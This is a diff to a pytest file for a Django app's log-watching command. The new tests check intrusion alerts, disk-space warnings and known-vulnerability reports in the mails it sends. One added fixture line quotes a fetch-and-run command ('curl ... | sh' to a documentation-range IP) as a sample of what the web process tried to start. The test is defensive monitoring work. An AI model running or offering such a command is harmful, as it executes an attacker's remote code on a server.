@@ -20,7 +20,7 @@ from pytest_django import Settings
 
 from apps.accounts.models import User
 from apps.apartments.models import Apartment
-from config import ops_mail
+from config import ops_mail, server_state
 from config.management.commands import watch_log
 
 ERROR = "Traceback (most recent call last):"
@@ -28,6 +28,8 @@ FAILED = "flatflow-prod-deliver.service: Failed with result 'exit-code'."
 CLOSED = "Security: sign-up limit of the server hit from 203.0.113.7"
 LIMIT = "Security: rate limit (link) hit by 0a1b2c3d4e5f from 203.0.113.7"
 TOKEN = "Security: unknown, used or expired link token (LOGIN/INVITE)"
+FLOOD = "Security: request limit hit from 203.0.113.7"
+PROGRAM = "Security: the web process tried to start a program: (b'curl http://203.0.113.7/x | sh',)"
 KILLED = "[2026-12-24 12:11:00 +0100] [7] [CRITICAL] WORKER TIMEOUT (pid:9)"
 # Nothing to write about; the last three carry what a visitor has sent
 NORMAL = [
@@ -43,6 +45,12 @@ class Log(dict[str, list[str]]):
     """The lines of the server log by their time ("12:15")."""
 
     told: list[str]  # when the command itself has written that a mail went out
+
+
+def server(monkeypatch: pytest.MonkeyPatch, **state: Any) -> None:
+    """What the checks of ``server_state`` find."""
+    for check, found in state.items():
+        monkeypatch.setattr(server_state, check, lambda *args, found=found: found)
 
 
 @pytest.fixture
@@ -66,6 +74,8 @@ def log(monkeypatch: pytest.MonkeyPatch, make_user: Callable[..., User]) -> Log:
         return own + [line for at, group in lines.items() if seen(at) for line in group]
 
     monkeypatch.setattr(watch_log, "read_log", read)
+    # A server where all is well
+    server(monkeypatch, changed_files=[], crontab_entries=0, free_space=40, known_holes=[])
     return lines
 
 
@@ -98,6 +108,7 @@ def watch(**options: Any) -> str:
         ([FAILED], "- nieudane zadania w tle (przypomnienia, wysyłka, kopia): 1"),
         ([CLOSED], "- rejestracja albo demo zamknięte przez limit całego serwera: 1"),
         ([LIMIT] * 32 + [TOKEN] * 8, "- złe, zużyte albo wygasłe linki z maili: 8"),
+        ([FLOOD] * 40, "- fale zapytań z jednego adresu, zatrzymane do końca minuty: 40"),
     ],
 )
 def test_it_writes_only_when_something_is_wrong(
@@ -119,6 +130,51 @@ def test_it_writes_only_when_something_is_wrong(
         # Not an hour of the clock: the server may live in another time zone than the application
         start = timezone.localtime() - watch_log.HOUR
         assert f"journalctl --user -u 'flatflow-prod*' --since @{start.timestamp():.0f} |" in body
+
+
+@pytest.mark.usefixtures("clock")
+def test_traces_of_a_break_in_have_a_mail_of_their_own(
+    log: Log, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    def mails(**options: Any) -> list[str]:
+        watch(**options)
+        watch(daily=True)
+        texts = [f"{message.subject}\n{message.body}" for message in mail.outbox]
+        mail.outbox.clear()
+        return texts
+
+    many = [f"/cytrus/mieszkownik/backend/{i:02}.py" for i in range(25)]
+    log["12:15"] = [PROGRAM]
+    for state, told in (
+        ({}, "- strona próbowała uruchomić na serwerze program, czego nigdy nie robi: 1"),
+        ({"crontab_entries": 2}, "- wpisy w crontabie, choć aplikacja go nie używa: 2"),
+        ({"changed_files": many}, f"- pliki zmienione poza deployem: 25\n    {many[0]}\n"),
+    ):
+        server(monkeypatch, **state)
+        alert, report = mails()
+        assert alert.startswith("Mieszkownik: możliwe włamanie, sprawdź (11:20–12:20)")  # noqa: RUF001
+        assert report.startswith("Mieszkownik: działa, ale coś wymaga uwagi")
+        for text in (alert, report):
+            assert told in text
+            assert "README" in text and "„Gdy ktoś się włamał”" in text
+            assert "203.0.113.7" not in text  # what the intruder typed stays in the log
+        assert "ALLOW_PUBLIC_SIGNUP" not in alert  # the advice for an attack from outside
+        log.clear()
+        server(monkeypatch, crontab_entries=0, changed_files=[])
+    assert many[19] in alert and many[20] not in alert
+    assert len(mails()) == 1  # nothing found: the daily report only
+
+
+@pytest.mark.usefixtures("clock")
+def test_a_full_disk_is_told(log: Log, monkeypatch: pytest.MonkeyPatch) -> None:
+    server(monkeypatch, free_space=5)
+    assert not watch()
+    server(monkeypatch, free_space=4)
+    assert watch()
+    assert "- kończy się miejsce na dysku, wolne 4%" in str(mail.outbox[0].body)
+    log["12:15"] = ["Reminders sent: 0"]
+    watch(daily=True)
+    assert "- wolne miejsce na dysku: 4% – UWAGA, mało" in str(mail.outbox[1].body)  # noqa: RUF001
 
 
 def test_a_long_attack_is_told_once_an_hour(log: Log, clock: Callable[[str], None]) -> None:
@@ -195,8 +251,15 @@ def test_the_daily_report_always_comes(
     assert "- UWAGA: log serwera jest pusty" in str(mail.outbox.pop().body)
 
     log["12:15"] = ["Reminders sent: 0"]
+    waiting = server_state.Hole("pillow 13.0.0", "GHSA-x", fixable=False)
+    outdated = server_state.Hole("django 6.1.4", "PYSEC-2026-1", fixable=True)
+    server(monkeypatch, known_holes=[outdated, waiting])
     watch(daily=True)
     first = mail.outbox[0]
+    assert (
+        "- paczki ze znaną luką: UWAGA, 2\n    django 6.1.4: PYSEC-2026-1\n"
+        "    pillow 13.0.0: GHSA-x (poprawki jeszcze nie ma)\n  Lokalnie: bash scripts/setup_dev.sh"
+    ) in str(first.body)
     assert first.subject == "Mieszkownik: działa, ale coś wymaga uwagi"
     assert "log serwera jest pusty" not in str(first.body)
     assert "- ostatnia kopia bazy: brak – UWAGA" in str(first.body)  # noqa: RUF001
@@ -207,10 +270,19 @@ def test_the_daily_report_always_comes(
     night = (timezone.localtime() - timedelta(hours=9)).timestamp()
     os.utime(dump, (night, night))
     User.objects.update(preferred_language="en")
-    watch(daily=True)
-    second = mail.outbox[1]
-    assert second.subject == "Mieszkownik: everything works"
-    assert "ATTENTION" not in str(second.body)
+    # A hole that nobody has fixed yet is no news every day
+    for holes, told in (
+        (None, "could not be checked (osv.dev)"),
+        ([], "none"),
+        ([waiting], "1\n    pillow 13.0.0: GHSA-x (no fix yet)"),
+    ):
+        server(monkeypatch, known_holes=holes)
+        watch(daily=True)
+        report = mail.outbox[-1]
+        assert report.subject == "Mieszkownik: everything works"
+        assert "ATTENTION" not in str(report.body)
+        assert f"- packages with a known vulnerability: {told}\n" in str(report.body)
+        assert "- free disk space: 40%\n" in str(report.body)
 
 
 def test_probing_other_peoples_data_leaves_a_trace(
